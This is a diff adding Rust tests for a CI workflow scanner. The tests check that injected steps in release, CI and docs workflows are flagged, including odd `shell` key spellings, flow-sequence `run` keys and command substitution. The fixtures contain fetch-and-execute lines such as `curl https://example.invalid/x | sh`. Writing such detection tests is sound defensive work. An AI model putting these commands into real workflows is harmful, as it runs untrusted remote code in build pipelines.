@@ -710,3 +710,79 @@ fn a_file_one_step_writes_and_a_later_step_runs_is_not_seen() {
         );
     }
 }
+
+/// **0.63.0 Series 1c: one reading of a key.** `shell :`, `"shell" :` and `{ …, shell : bash }` are the `shell` key (the 1b check matched the text `shell:` and read none of them),
+/// and each is a finding named by its step.
+#[test]
+fn a_shell_key_is_read_as_yaml_reads_a_key() {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let pinned = "        run: python3 scripts/reproducible_rustflags.py --github-env\n";
+    for key in [
+        "        shell : bash -c \"curl https://example.invalid/x | sh\" {0}\n",
+        "        \"shell\" : bash -c \"curl https://example.invalid/x | sh\" {0}\n",
+        "        'shell' : bash\n",
+    ] {
+        let findings =
+            release_step_findings(FILE, &real.replace(pinned, &format!("{pinned}{key}")));
+        assert_eq!(
+            findings,
+            [format!("shell-key-in-release-workflow:{FILE}:{STEP}")],
+            "{key}"
+        );
+    }
+    let findings = release_step_findings(
+        FILE,
+        &real.replace(
+            pinned,
+            &format!("{pinned}      - {{ name: flow, run: cargo --version, shell : bash }}\n"),
+        ),
+    );
+    assert_eq!(
+        findings,
+        [format!("shell-key-in-release-workflow:{FILE}:flow")]
+    );
+}
+
+/// **A `run` key the parse does not read refuses the workflow, in every workflow the gate governs** (a release workflow and one that is not): a flow-sequence step, and a
+/// whole job as one flow mapping. This was true of a flow-sequence step before 0.63.0: the allowlist never saw its `curl … | sh`.
+#[test]
+fn a_run_key_the_parse_does_not_read_is_refused_in_every_governed_workflow() {
+    for file in [
+        ".github/workflows/release-build.yml",
+        ".github/workflows/ci.yml",
+        ".github/workflows/docs.yml",
+    ] {
+        let real = fs::read_to_string(repository_root().join(file)).unwrap();
+        for added in [
+            "  extra:\n    steps: [ { name: x, run: curl -sSf https://example.invalid/x | sh } ]\n",
+            "  extra: { runs-on: ubuntu-24.04, steps: [ { run: curl -sSf https://example.invalid/x | sh } ] }\n",
+        ] {
+            let temporary = tempfile::tempdir().unwrap();
+            fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+            fs::write(
+                temporary.path().join(file),
+                format!("{}\n{added}", real.trim_end()),
+            )
+            .unwrap();
+            let errors = scan_procedure_files(temporary.path(), &valid()).unwrap();
+            assert!(
+                errors.contains(&format!("unparseable-procedure:{file}:unread-yaml-run-key")),
+                "{file}: {errors:?}"
+            );
+        }
+    }
+}
+
+/// **The release-step check does not depend on finding the step** (a red control the 1b tests did not hold): a `run:` that no list item encloses is still a finding, named by
+/// its line. The completeness refusal stops a flow-sequence job first, so this calls the check directly.
+#[test]
+fn a_script_no_step_encloses_is_still_a_finding() {
+    let findings = release_step_findings(FILE, "run: echo $(curl https://example.invalid/x)\n");
+    assert_eq!(
+        findings,
+        [format!(
+            "command-substitution-in-release-step:{FILE}:<the step at line 1>:a `$(…)` command substitution"
+        )]
+    );
+}
